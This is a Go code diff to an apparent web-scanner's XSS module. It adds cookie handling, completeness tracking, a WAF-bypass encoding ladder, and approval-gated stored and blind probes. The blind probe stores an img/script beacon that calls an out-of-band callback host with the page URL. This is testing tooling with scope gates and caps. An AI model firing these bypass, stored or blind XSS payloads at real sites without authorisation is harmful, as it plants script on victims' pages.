@@ -593,6 +593,10 @@ func xssBypassForms(payload, encoding string) (sent, landed string) {
 func xssDeepSend(c *core.Client, scope *core.Scope, pt xssDeepPoint, value string, approved bool) *core.Result {
 	var res *core.Result
 	var err error
+	cookieHdr := map[string]string{}
+	if pt.cookies != "" && pt.kind != "cookie" {
+		cookieHdr["Cookie"] = pt.cookies
+	}
 	switch pt.kind {
 	case "post-form":
 		body := url.Values{}
@@ -600,7 +604,7 @@ func xssDeepSend(c *core.Client, scope *core.Scope, pt xssDeepPoint, value strin
 			body.Set(f, xssBenignFieldValue(f))
 		}
 		body.Set(pt.param, value)
-		res, err = c.PostForm(pt.action, body, approved)
+		res, err = c.PostFormWithHeaders(pt.action, body, cookieHdr, approved)
 	case "post-json":
 		m := map[string]string{}
 		for _, f := range pt.fields {
@@ -608,14 +612,22 @@ func xssDeepSend(c *core.Client, scope *core.Scope, pt xssDeepPoint, value strin
 		}
 		m[pt.param] = value
 		b, _ := json.Marshal(m)
-		res, err = c.PostJSON(pt.action, b, approved)
+		res, err = c.PostJSONWithHeaders(pt.action, b, cookieHdr, approved)
 	case "header":
-		_, res, err = fetchProbeHeaders(c, scope, pt.target, map[string]string{pt.header: value})
+		hdr := map[string]string{pt.header: value}
+		for k, v := range cookieHdr {
+			hdr[k] = v
+		}
+		_, res, err = fetchProbeHeaders(c, scope, pt.target, hdr)
 	case "cookie":
 		cookie := withCookieValue(pt.cookies, strings.TrimPrefix(pt.param, "cookie:"), value)
 		res, err = c.DoWithCookie("GET", pt.target, approved, cookie)
 	default:
-		_, res, err = fetchProbe(c, scope, probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, value))
+		if pt.cookies != "" {
+			_, res, err = fetchProbeHeaders(c, scope, probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, value), cookieHdr)
+		} else {
+			_, res, err = fetchProbe(c, scope, probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, value))
+		}
 	}
 	if err != nil || res == nil {
 		return nil
@@ -669,6 +681,13 @@ func wafBrowserUAHeadersXSS(pt xssDeepPoint) map[string]string {
 // no header variant (the cookie send API takes no headers) —
 // the selector never returns one for them.
 func xssDeepSendHeaders(c *core.Client, scope *core.Scope, pt xssDeepPoint, value string, headers map[string]string, approved bool) *core.Result {
+	if pt.cookies != "" && pt.kind != "cookie" {
+		merged := map[string]string{"Cookie": pt.cookies}
+		for k, v := range headers {
+			merged[k] = v
+		}
+		headers = merged
+	}
 	var res *core.Result
 	var err error
 	switch pt.kind {
@@ -881,6 +900,13 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 	deepCap := opts.DeepCap(XSSDeepCap)
 
 	points, cskips := CollectXSSDeepPoints(inv, sessionCookie)
+	if opts.SessionCookie != "" {
+		for i := range points {
+			if points[i].kind != "cookie" {
+				points[i].cookies = opts.SessionCookie
+			}
+		}
+	}
 	skips = append(skips, cskips...)
 	stats.Points = len(points)
 	for _, p := range points {
@@ -946,6 +972,17 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 		return true
 	}
 	n := 0
+	// NEXT140(a) cell emission: ek cell per owned point,
+	// nosql exemplar shape. Inert marker dual-role hai --
+	// control bhi, reflect probe bhi, Probes me gin-na sahi
+	// hai (counted-control hack mana). DOM sink scan cell
+	// is wave me nahi (named seema): DOM candidate bina
+	// cell ke dikhega, probes ghadna jhooth hoga.
+	cells := newCellTrack(opts, "xss-deep", "xss", &sent)
+	refs := make([]cellRef, len(points))
+	for i, p := range points {
+		refs[i] = cellRef{p.target, p.param, p.kind}
+	}
 	// H16 ID namespace (2026-12-03, defect (e)): the deep runner
 	// mints its own EV-H16D-* IDs, never EV-H16-*. The H16 taint
 	// hunter (RunH16, module h16_clientside) already owns EV-H16-*
@@ -975,13 +1012,91 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 		}
 		return []string{}
 	}
-	for _, pt := range points {
+	for pi, pt := range points {
 		if opts.Cancelled() {
+			cells.finish()
+			cells.remaining(refs[pi:], "cancelled: hunt stop/watchdog before this point was probed")
 			skips = append(skips, deepCancelSkip("xss-deep"))
 			return out, stats, skips
 		}
+		if sent >= deepCap {
+			// Break, return nahi: DOM scan cap ke baad bhi chalega.
+			stats.Capped = true
+			cells.finish()
+			cells.remaining(refs[pi:], fmt.Sprintf("budget-cap: xss-deep cap %d reached before this point was probed", deepCap))
+			break
+		}
+		cells.begin(pt.target, pt.param, pt.kind)
 		marker := xssUniqueMarker() // per-point canary: no cross-point contamination
 		confirmed := false
+		// NEXT140(a) completeness tracking. Applicable:
+		// reflect hamesha; reflected sirf exploitable
+		// context ya 403-bypass raasta; stored/blind sirf
+		// POST. Inapplicable expected set me aata hi nahi.
+		isPOST := pt.kind == "post-form" || pt.kind == "post-json"
+		done := map[string]bool{}
+		incompleteWhy := map[string]string{}
+		markDone := func(m string) { done[m] = true; cells.methodDone(m) }
+		markCandidate := func(m, sig string) { done[m] = true; cells.candidate(m, sig) }
+		markIncomplete := func(m, why string) {
+			if incompleteWhy[m] == "" {
+				incompleteWhy[m] = why
+			}
+		}
+		capWhy := func() string {
+			if opts.Cancelled() {
+				return "cancelled mid-method"
+			}
+			return "budget-cap mid-method"
+		}
+		marker403 := false
+		reflectedApplicable := false
+		reflectedBlocked := false
+		// finalizePoint completeness guard lagata hai:
+		// candidate nahi + applicable adhoora = degraded
+		// incomplete; marker 403 negative proven-clean
+		// kabhi nahi.
+		finalizePoint := func() {
+			if confirmed {
+				return
+			}
+			var missing []string
+			if !done["reflect"] {
+				why := incompleteWhy["reflect"]
+				if why == "" {
+					why = "not attempted"
+				}
+				missing = append(missing, "reflect "+why)
+			}
+			if reflectedApplicable && !done["reflected"] {
+				why := incompleteWhy["reflected"]
+				if why == "" {
+					why = "not attempted"
+				}
+				missing = append(missing, "reflected "+why)
+			}
+			if isPOST && !done["stored"] {
+				why := incompleteWhy["stored"]
+				if why == "" {
+					why = "not attempted"
+				}
+				missing = append(missing, "stored "+why)
+			}
+			if isPOST && !done["blind"] {
+				why := incompleteWhy["blind"]
+				if why == "" {
+					why = "not attempted"
+				}
+				missing = append(missing, "blind "+why)
+			}
+			if marker403 && len(missing) == 0 {
+				cells.degraded("waf-blocked: inert marker 403 and bypass payload did not land; negative unproven")
+				return
+			}
+			if len(missing) > 0 {
+				cells.degraded("incomplete: " + strings.Join(missing, "; ") + "; partial coverage is not proven-clean")
+			}
+		}
 		// WAF-aware probe (Resilience Phase B): send a value,
 		// and when the response is WAF-blocked, automatically
 		// retry with the next bypass variant (within the
@@ -1021,11 +1136,23 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 		// to the bypass ladder.
 		var ctx xssContext
 		var ctxOK bool
-		if send() {
+		if !send() {
+			markIncomplete("reflect", capWhy())
+		} else {
 			t0 := time.Now()
 			res := xssDeepSend(c, scope, pt, marker, approved)
 			emitProbe(t0, "xss-deep", pt.param, "magic:xss", "magic", probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, marker), res)
+			if res == nil {
+				markIncomplete("reflect", "transport failure on inert marker; control did not answer")
+			}
 			if res != nil {
+				markDone("reflect")
+				if res.Status == 403 {
+					// Marker 403 control nahi hai.
+					marker403 = true
+				} else {
+					cells.control(res.Status)
+				}
 				if off := strings.Index(res.Body, marker); off >= 0 {
 					stats.Reflections++
 					ctx = classifyXSSContext(res.Body, off, marker)
@@ -1036,6 +1163,7 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 						stats.NotExploit++
 					}
 				} else if res.Status == 403 {
+					reflectedApplicable = true
 					// No reflection, 403-filtered: the WAF
 					// bypass may still work (the tag payload
 					// via the probe — case-mix/entities, then
@@ -1043,12 +1171,20 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 					// bounds). This replaces the old manual
 					// case-mix/entities loop.
 					if payload, ok := xssPayloadForContext(xssContext{kind: "html-text"}, marker); ok {
-						if !confirmed && send() {
+						if !confirmed && !send() {
+							markIncomplete("reflected", capWhy()+" on 403-bypass payload")
+						} else if !confirmed {
 							tB := time.Now()
 							resB, variant, landed := probe(payload)
 							emitProbe(tB, "xss-deep", pt.param, "magic:xss", "magic", probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, payload), resB)
+							if resB == nil {
+								markIncomplete("reflected", "transport failure on 403-bypass payload")
+							} else if !(xssRenderable(resB) && xssPayloadLanded(resB.Body, landed, marker)) {
+								markIncomplete("reflected", "waf-blocked: inert marker 403 and bypass payload did not land; negative unproven")
+							}
 							if resB != nil && xssRenderable(resB) && xssPayloadLanded(resB.Body, landed, marker) {
 								confirmed = true
+								markCandidate("reflected", "payload landed in executable html-text context")
 								stats.BypassHits++
 								extras := postExtras(pt)
 								detail := "the plain tag payload landed after a 403 on the marker. Confirm the sink with a live DOM check before reporting."
@@ -1071,14 +1207,28 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 		// WAF-blocked payload with the next bypass variant
 		// (this replaces the old 403-triggered ladder, which
 		// only tried case-mix/entities).
+		if ctxOK {
+			reflectedApplicable = true
+		}
 		if !confirmed && ctxOK {
 			payload, ok := xssPayloadForContext(ctx, marker)
-			if ok && send() {
+			if !ok {
+				reflectedApplicable = false
+			}
+			if ok && !send() {
+				markIncomplete("reflected", capWhy())
+			} else if ok {
 				t1 := time.Now()
 				res2, variant, landed := probe(payload)
 				emitProbe(t1, "xss-deep", pt.param, "magic:xss", "magic", probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, payload), res2)
+				if res2 == nil {
+					markIncomplete("reflected", "transport failure on payload")
+				} else if waf.Detect(res2) != waf.SignalNotBlocked && !(xssRenderable(res2) && xssPayloadLanded(res2.Body, landed, marker)) {
+					reflectedBlocked = true
+				}
 				if res2 != nil && xssRenderable(res2) && xssPayloadLanded(res2.Body, landed, marker) {
 					confirmed = true
+					markCandidate("reflected", "payload landed in executable "+ctx.kind+" context")
 					stats.PayloadHits++
 					extras := postExtras(pt)
 					if tok := xssProofVariant(variant); tok != "" {
@@ -1113,16 +1263,51 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 					// the runner's probe budget, not the WAF
 					// Session's.
 					if ctx.kind == "html-text" || ctx.kind == "style" || ctx.kind == "raw-text" {
-						for _, enc := range xssRemainingEncodings(variant) {
-							if confirmed || !send() {
+						// NEXT133 adaptive ladder: encoding pool
+						// wahi, volume wahi, kram signal se --
+						// angle stripped mila to entities upar,
+						// challenge par rukna.
+						encs := xssRemainingEncodings(variant)
+						ladder := NewLadderQueue("xss", xssEncodingLadderCandidates(encs), len(encs))
+						lsig := deriveLadderSignal(nil, res2, payload)
+						lsig.Context = ctx.kind
+						rung := 0
+						for {
+							if confirmed {
 								break
 							}
+							candL, reasonL, okL := ladder.Next(lsig)
+							if !okL {
+								if stopped, why := ladder.Stopped(); stopped {
+									cells.degraded("ladder-stop: " + why)
+									markIncomplete("reflected", "ladder-stop: "+why)
+									skips = append(skips, "xss-deep: ladder-stop "+pt.target+" ("+pt.param+"): "+why)
+								}
+								break
+							}
+							if !send() {
+								markIncomplete("reflected", capWhy()+" during encoding ladder")
+								break
+							}
+							enc := candL.Text
+							rung++
 							sentVal, landed2 := xssBypassForms(payload, enc)
 							tB := time.Now()
 							resB := xssDeepSend(c, scope, pt, sentVal, approved)
 							emitProbe(tB, "xss-deep", pt.param, "magic:xss", "magic", probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, sentVal), resB)
-							if resB != nil && xssRenderable(resB) && xssPayloadLanded(resB.Body, landed2, marker) {
+							if resB == nil {
+								markIncomplete("reflected", "transport failure during encoding ladder")
+							}
+							hit := resB != nil && xssRenderable(resB) && xssPayloadLanded(resB.Body, landed2, marker)
+							outSig := deriveLadderSignal(nil, resB, sentVal)
+							outcome := ladderOutcome(resB, hit)
+							emitLadderRung(opts, "xss-deep", "xss", pt.target, pt.param, pt.kind, rung, lsig, candL, reasonL, outcome, outSig)
+							emitProfileObservation(opts, pt.target, pt.param, pt.kind, "probe", resB, outSig)
+							ladder.Feedback(candL, outcome)
+							lsig = mergeLadderSignal(lsig, outSig)
+							if hit {
 								confirmed = true
+								markCandidate("reflected", "payload landed in executable "+ctx.kind+" context")
 								stats.BypassHits++
 								extras := append([]string{"encoding=" + enc}, postExtras(pt)...)
 								if ctx.kind == "raw-text" {
@@ -1137,6 +1322,15 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 				}
 			}
 		}
+		// Reflected method poora: payload jawab aaya aur
+		// (filter ladder chala to) ladder poora attempted.
+		// WAF-blocked jawab negative saboot nahi hai.
+		if reflectedBlocked && !done["reflected"] {
+			markIncomplete("reflected", "waf-blocked: payload response blocked; negative unproven")
+		}
+		if reflectedApplicable && !done["reflected"] && incompleteWhy["reflected"] == "" {
+			markDone("reflected")
+		}
 		// (4) stored: POST points only. Submit the tag payload,
 		// then re-fetch the view page (the form's page, or the
 		// endpoint itself for JSON points) and look for the
@@ -1150,25 +1344,38 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 		// the stored step for this point; Deny+stop stops
 		// the runner (checked after the block below).
 		storedGate := gate.DecisionAllowOnce
-		if !confirmed && (pt.kind == "post-form" || pt.kind == "post-json") {
+		if !confirmed && isPOST {
 			storedPayload := "<svg/onload=" + marker + ">"
 			storedGate = consultGate(opts, gate.NewCard("xss", "stored-probe", "POST", pt.target, pt.param, "magic:xss", storedPayload, "this will store a payload on the target", inScopePack(scope, pt.target)))
 			if storedGate == gate.DecisionDeny {
+				markIncomplete("stored", "approve-gate: stored-probe denied; xss cell partial")
 				skips = append(skips, "xss-deep: stored probe for "+pt.target+" ("+pt.param+"): "+GateDeniedReason)
 			}
 		}
-		if !confirmed && (pt.kind == "post-form" || pt.kind == "post-json") && storedGate.Allowed() && send() {
+		if !confirmed && isPOST && storedGate.Allowed() && !send() {
+			markIncomplete("stored", capWhy())
+		} else if !confirmed && isPOST && storedGate.Allowed() {
 			storedPayload := "<svg/onload=" + marker + ">"
 			tS := time.Now()
 			resS, variant, landed := probe(storedPayload)
 			emitProbe(tS, "xss-deep", pt.param, "magic:xss", "magic", probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, storedPayload), resS)
+			if resS == nil {
+				markIncomplete("stored", "transport failure on stored submit")
+			}
 			if resS != nil {
 				viewURL := pt.page
 				if pt.kind == "post-json" {
 					viewURL = pt.target
 				}
-				if send() {
+				if !send() {
+					markIncomplete("stored", capWhy()+" before view fetch")
+				} else {
 					_, viewRes, verr := fetchProbe(c, scope, viewURL)
+					if verr != nil || viewRes == nil {
+						markIncomplete("stored", "transport failure on view fetch")
+					} else {
+						markDone("stored")
+					}
 					// The view holds the LANDED form (for an
 					// entities bypass, the app decodes back to
 					// the plain payload; for case-mix, the
@@ -1184,6 +1391,11 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 						// proves execution.
 						rendered := xssRenderable(viewRes) && xssPayloadLanded(viewRes.Body, landed, marker)
 						confirmed = true
+						if rendered {
+							markCandidate("stored", "submitted payload renders on view page")
+						} else {
+							markCandidate("stored", "submitted payload persists verbatim on view page (persistence-only)")
+						}
 						stats.StoredHits++
 						extras := append(postExtras(pt), "view="+viewURL)
 						if tok := xssProofVariant(variant); tok != "" {
@@ -1209,6 +1421,10 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 			}
 		}
 		if storedGate == gate.DecisionDenyStop {
+			markIncomplete("stored", "approve-gate: gate stopped the runner; xss cell partial")
+			finalizePoint()
+			cells.finish()
+			cells.remaining(refs[pi+1:], "approve-gate: gate stopped the runner before this point was probed")
 			skips = append(skips, "xss-deep: "+GateStoppedReason)
 			return out, stats, skips
 		}
@@ -1228,25 +1444,45 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 		blindTok := ""
 		beaconTok := ""
 		blindPayload := ""
-		if !confirmed && oastOK && (pt.kind == "post-form" || pt.kind == "post-json") {
-			// Wave4: fetch token (img render) + JS beacon token
-			// (execution). Fetch alone is fetch-rung, never
-			// claimed as executed XSS; the beacon carries only
-			// the firing page URL, no cookie/DOM harvesting.
-			blindTok = oast.PointToken("b1")
-			beaconTok = oast.PointToken("b2")
-			blindPayload = `<img src="` + oast.MarkerURL(oastURL, blindTok) + `"><script>new Image().src="` +
-				oast.MarkerURL(oastURL, beaconTok) + `?u="+encodeURIComponent(location.href)</script>`
-			blindGate = consultGate(opts, gate.NewCard("xss", "blind-probe", "POST", pt.target, pt.param, "magic:xss", blindPayload, "registers an out-of-band callback token and stores a payload on the target", inScopePack(scope, pt.target)))
+		if !confirmed && isPOST && !oastOK {
+			markIncomplete("blind", "oast-not-configured: blind method not attempted; xss cell partial")
+		}
+		if !confirmed && oastOK && isPOST {
+			// NEXT140(a): token mint gate ke BAAD hi hoga.
+			// Card par payload ka shape + collaborator host
+			// dikhta hai, token placeholder hai -- bina
+			// approve na token banta hai, na register hota
+			// hai, na submit jata hai (ran 0).
+			cardPayload := `<img src="` + oast.MarkerURL(oastURL, "<token-minted-after-approve>") + `"><script>new Image().src="` +
+				oast.MarkerURL(oastURL, "<beacon-token-minted-after-approve>") + `?u="+encodeURIComponent(location.href)</script>`
+			blindGate = consultGate(opts, gate.NewCard("xss", "blind-probe", "POST", pt.target, pt.param, "magic:xss", cardPayload, "registers an out-of-band callback token and stores a payload on the target", inScopePack(scope, pt.target)))
 			if blindGate == gate.DecisionDeny {
+				markIncomplete("blind", "approve-gate: blind-probe denied; xss cell partial")
 				skips = append(skips, "xss-deep: blind probe for "+pt.target+" ("+pt.param+"): "+GateDeniedReason)
+			}
+			if blindGate.Allowed() {
+				// Wave4: fetch token (img render) + JS beacon
+				// token (execution). Fetch alone is fetch-rung,
+				// never claimed as executed XSS; the beacon
+				// carries only the firing page URL, no
+				// cookie/DOM harvesting.
+				blindTok = oast.PointToken("b1")
+				beaconTok = oast.PointToken("b2")
+				blindPayload = `<img src="` + oast.MarkerURL(oastURL, blindTok) + `"><script>new Image().src="` +
+					oast.MarkerURL(oastURL, beaconTok) + `?u="+encodeURIComponent(location.href)</script>`
 			}
 		}
 		if blindGate == gate.DecisionDenyStop {
+			markIncomplete("blind", "approve-gate: gate stopped the runner; xss cell partial")
+			finalizePoint()
+			cells.finish()
+			cells.remaining(refs[pi+1:], "approve-gate: gate stopped the runner before this point was probed")
 			skips = append(skips, "xss-deep: "+GateStoppedReason)
 			return out, stats, skips
 		}
-		if !confirmed && oastOK && (pt.kind == "post-form" || pt.kind == "post-json") && blindGate.Allowed() && send() {
+		if !confirmed && oastOK && isPOST && blindGate.Allowed() && !send() {
+			markIncomplete("blind", capWhy())
+		} else if !confirmed && oastOK && isPOST && blindGate.Allowed() {
 			tok := blindTok
 			tB := time.Now()
 			// The probe retries a WAF-blocked blind submit
@@ -1254,11 +1490,16 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 			// its OAST token) is the same on every retry, so
 			// the callback still maps to this submit.
 			_ = oast.AppendRecord(scope.OASTHome, oast.Record{Token: tok, Class: "blind-xss-fetch",
-				Hunter: "h16_payload", Method: "POST", Endpoint: pt.target, Param: pt.param})
+				Hunter: "h16_payload", Method: "POST", Endpoint: pt.target, Param: pt.param,
+				ChainID: opts.OASTChainID, StepID: opts.OASTStepID, RunDir: opts.OASTRunDir})
 			_ = oast.AppendRecord(scope.OASTHome, oast.Record{Token: beaconTok, Class: "blind-xss-beacon",
-				Hunter: "h16_payload", Method: "POST", Endpoint: pt.target, Param: pt.param})
+				Hunter: "h16_payload", Method: "POST", Endpoint: pt.target, Param: pt.param,
+				ChainID: opts.OASTChainID, StepID: opts.OASTStepID, RunDir: opts.OASTRunDir})
 			resB, _, _ := probe(blindPayload)
 			emitProbe(tB, "xss-deep", pt.param, "magic:xss", "magic", probeURL(injectPoint{target: pt.target, param: pt.param, kind: "query"}, blindPayload), resB)
+			if resB == nil {
+				markIncomplete("blind", "transport failure on blind submit")
+			}
 			if resB != nil {
 				// Beacon first (executed rung), fetch second.
 				hitTok, hitClass, rung, confidence := beaconTok, "blind-xss-beacon", "executed", "High"
@@ -1267,8 +1508,17 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 					hitTok, hitClass, rung, confidence = tok, "blind-xss-fetch", "fetch-only", "Low"
 					hit, _ = oast.WaitForHitCtx(opts.Context(), oastURL, tok, scope.OASTLogPaths, 2*time.Second)
 				}
+				if hit == nil && opts.Cancelled() {
+					markIncomplete("blind", "cancelled during callback wait; negative unproven")
+				} else if hit == nil {
+					// Callback wait poora (beacon 8s + fetch
+					// 2s): negative sirf usi window tak ka hai,
+					// delayed callback named seema hai.
+					markDone("blind")
+				}
 				if hit != nil {
 					confirmed = true
+					markCandidate("blind", "OAST callback rung="+rung)
 					stats.BlindHits++
 					_ = oast.MarkHit(scope.OASTHome, oast.Record{Token: hitTok, Class: hitClass,
 						Hunter: "h16_payload", Method: "POST", Endpoint: pt.target, Param: pt.param}, hit, false)
@@ -1283,7 +1533,9 @@ func RunXSSDeepOpts(c *core.Client, inv discovery.Inventory, scope *core.Scope, 
 				}
 			}
 		}
+		finalizePoint()
 	}
+	cells.finish()
 	if stats.Capped {
 		skips = append(skips, fmt.Sprintf("xss-deep: cap reached (%d) — remaining points not probed", deepCap))
 	}
